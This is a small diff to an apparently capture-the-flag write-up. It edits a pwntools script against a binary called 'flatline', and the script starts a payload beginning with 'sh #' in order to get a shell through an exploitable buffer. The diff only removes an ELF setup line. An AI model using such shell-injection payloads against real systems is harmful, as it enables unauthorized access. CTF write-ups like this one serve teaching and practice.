@@ -45,7 +45,6 @@ So we just have to fill the exploitable buffer with `sh #` + random characters a
 ```python
 from pwn import *
 
-elf = context.binary = ELF('./flatline')
 p = process('./flatline')
 
 payload = b"sh #"
